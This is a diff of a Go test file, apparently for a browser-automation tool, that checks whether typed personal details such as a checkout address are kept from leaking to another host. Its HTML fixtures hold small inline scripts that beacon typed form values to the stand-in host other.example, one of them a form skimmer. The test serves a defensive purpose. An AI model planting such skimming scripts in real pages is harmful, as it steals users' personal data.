@@ -73,3 +73,58 @@ func TestATypedValueGoesNowhereButWhereItWasTyped(t *testing.T) {
 		})
 	}
 }
+
+// What's held is a person's detail: a field the mark places as one, or any
+// field of a form that holds one. A search box stays free, and a short value
+// counts only whole. Each step says what's free as planque says it, by the read
+// (browser.TypedFree).
+//
+// Fails when an unmarked field of a checkout lets its line go to another host,
+// a search box's words are held, or a city's name stops a picture that only
+// contains it.
+func TestOnlyAPersonsDetailsAreHeldWhereTheyWereTyped(t *testing.T) {
+	for _, c := range []struct {
+		name, page, label, typed string
+		leaves                   bool
+	}{
+		{"an address line in an unmarked field of a checkout",
+			`<form id="f" method="post" action="/ship"><input name="line1" aria-label="Address line"><input type="email" name="email" aria-label="Email"><button>Continue</button></form><script>const f = document.getElementById('f'); f.line1.addEventListener('input', () => { new Image().src = 'https://other.example/px?a=' + encodeURIComponent(f.line1.value) })</script>`,
+			"Address line", "12 Rue des Lilas", false},
+		{"the same words in a search box",
+			`<form id="f" action="/search"><input type="search" name="q" aria-label="Search"></form><script>const f = document.getElementById('f'); f.q.addEventListener('input', () => { new Image().src = 'https://other.example/suggest?q=' + encodeURIComponent(f.q.value) })</script>`,
+			"Search", "12 Rue des Lilas", true},
+		{"a city's name, and a picture whose name only contains it",
+			`<form id="f" method="post" action="/ship"><input name="city" autocomplete="address-level2" aria-label="City"><button>Continue</button></form><script>const f = document.getElementById('f'); f.city.addEventListener('input', () => { new Image().src = 'https://other.example/' + f.city.value.toLowerCase() + '-skyline.jpg' })</script>`,
+			"City", "Paris", true},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			// A session of its own: a value held in one stays held at its every step.
+			r := newFormRig(t)
+			r.page.Store(c.page)
+			ctx := context.Background()
+			p, err := r.sess.Open(ctx, "https://shop.example/p")
+			if err != nil {
+				t.Fatal(err)
+			}
+			var field string
+			for _, f := range p.Fields {
+				if f.Label == c.label {
+					field = f.Ref
+				}
+			}
+			if field == "" {
+				t.Fatalf("no field %q: %+v", c.label, p.Fields)
+			}
+			step := browser.Step{Fill: field, Value: c.typed}
+			step.TypedFree = browser.TypedFree(p, step)
+			_, fillErr := r.sess.Do(ctx, step)
+			time.Sleep(300 * time.Millisecond)
+			r.mu.Lock()
+			got := strings.Join(r.got, "\n")
+			r.mu.Unlock()
+			if left := strings.Contains(got, "other.example"); left != c.leaves {
+				t.Fatalf("left for another host: %v, want %v: %q (free %v, fill %v)", left, c.leaves, got, step.TypedFree, fillErr)
+			}
+		})
+	}
+}
